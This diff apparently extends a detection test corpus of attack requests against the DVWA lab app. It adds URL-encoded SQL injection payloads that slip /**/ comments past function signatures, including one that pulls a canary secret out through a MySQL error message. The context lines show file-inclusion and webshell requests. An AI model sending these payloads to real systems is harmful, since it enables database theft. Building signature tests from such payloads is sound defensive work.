@@ -6774,3 +6774,25 @@ GET /vulnerabilities/fi/?page=/var/www/html/vulnerabilities/fi/source/low.php
 GET /vulnerabilities/fi/?page=/var/www/html/hackable/uploads/sh1.png&c=id
 GET /?template=/var/lib/php/sessions/sess_1234
 GET /?include=/var/tmp/payload.inc
+
+# --- BaaRai/ARTEX DVWA error-based SQLi follow-up (2026-12-25): a duplicate
+#     `id`, an `x'` prefix, and `/**/` between SQL function names and their
+#     parentheses bypassed the whitespace-only function signatures. The lab
+#     canary was exfiltrated through the MySQL XPATH error message. ---
+
+# The exact ARTEX canary-exfiltration request (duplicate id parameter).
+GET /vulnerabilities/sqli/?id=1&id=x%27+AND+concat%280x7e%2cextractvalue%2f%2a%2a%2f%281%2cconcat%280x7e%2c%28%2f%2a%2a%2fSELECT+secret+FROM+lab_canary+LIMIT+1%29%29%29%29+--+-&Submit=Submit
+
+# Comment-separated error-based functions, subqueries, and blind oracles with
+# a single injected parameter.
+GET /vulnerabilities/sqli/?id=x%27+AND+extractvalue%2f%2a%2a%2f%281%2cquery%29--+-
+GET /vulnerabilities/sqli/?id=1%27+AND+updatexml%2f%2a%2a%2f%281%2c1%2c1%29--+-
+GET /vulnerabilities/sqli/?id=1%27+AND+floor%2f%2a%2a%2f%28rand%2f%2a%2a%2f%280%29%29--+-
+GET /vulnerabilities/sqli/?id=1%27+AND+%28%2f%2a%2a%2fSELECT+user%28%29%29--+-
+GET /vulnerabilities/sqli/?id=1%27+AND+database%2f%2a%2a%2f%28%29%3D0x64767761--+-
+GET /vulnerabilities/sqli/?id=1%27+OR+if%2f%2a%2a%2f%281%3D1%2c1%2c0%29--+-
+
+# The same function separator in a form body, cookie, and header value.
+POST /vulnerabilities/sqli/ header="Content-Type: application/x-www-form-urlencoded" body="id=x%27+AND+extractvalue%2f%2a%2a%2f%281%2cquery%29--+-&Submit=Submit"
+GET /vulnerabilities/sqli/?id=1 header="Cookie: id=x%27%20AND%20extractvalue%2f%2a%2a%2f%281%2cquery%29--+-"
+GET /vulnerabilities/sqli/?id=1 header="X-Forwarded-For: x%27%20AND%20extractvalue%2f%2a%2a%2f%281%2cquery%29--+-"
